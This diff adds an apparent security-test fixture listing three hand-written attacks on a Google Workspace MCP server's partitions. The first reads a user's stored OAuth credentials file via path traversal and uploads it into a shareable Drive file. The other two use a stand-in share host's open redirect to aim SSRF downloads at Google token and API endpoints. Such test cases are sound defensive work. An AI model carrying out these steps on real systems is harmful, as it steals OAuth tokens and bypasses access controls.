@@ -1,0 +1,56 @@
+# Hand-written attacks (load_manual) from the candidate list (Phase 14).
+attacks:
+- variant: traversal
+  i: update_drive_file__p8_mixed
+  j: update_drive_file__p0_mixed
+  action: fs::read
+  target: '{home}/.google_workspace_mcp/credentials/ana@corp.example.json'
+  arguments:
+    user_google_email: ana@corp.example
+    file_id: 1AbCdEf
+    file_path: '{home}/.google_workspace_mcp/credentials/ana@corp.example.json'
+  visible: 'yes'
+  note: 'Candidate pair 9/1: the stored OAuth token replaces the content of a Drive file the user can share. Reachable
+    because ALLOWED_FILE_DIRS=~; a non-Google file takes any bytes (passthrough). The source resolution is one statement
+    (`_resolve_import_media(...)`) whose read pattern is `*`.'
+- variant: redirect
+  i: update_drive_file__p8_mixed
+  j: update_drive_file__p0_mixed
+  action: net::connect
+  target: oauth2.googleapis.com
+  arguments:
+    user_google_email: ana@corp.example
+    file_id: 1AbCdEf
+    file_url: https://files.corp-share.example/go/src
+  extras:
+    hosts:
+      files.corp-share.example:
+        /go/src:
+          status: 302
+          location: https://oauth2.googleapis.com/token
+          headers:
+            Connection: close
+  visible: 'no'
+  note: 'Candidate pair 10/2: an open redirect on the allowed share host sends the URL download to the token endpoint,
+    which only the decorator partition (token refresh) holds. The SSRF guard follows redirects by hand and accepts
+    any global host. No Bearer or secret is sent, so the impact is low.'
+- variant: redirect
+  i: update_drive_file__p8_mixed
+  j: update_drive_file__p10_net_connect
+  action: net::connect
+  target: www.googleapis.com
+  arguments:
+    user_google_email: ana@corp.example
+    file_id: 1AbCdEf
+    file_url: https://files.corp-share.example/go/src
+  extras:
+    hosts:
+      files.corp-share.example:
+        /go/src:
+          status: 302
+          location: https://www.googleapis.com/drive/v3/about
+          headers:
+            Connection: close
+  visible: 'no'
+  note: 'Candidate pair 10/7: the same redirect toward the Drive API host, which the update partition holds; the
+    download''s partition holds only the file_url''s host.'
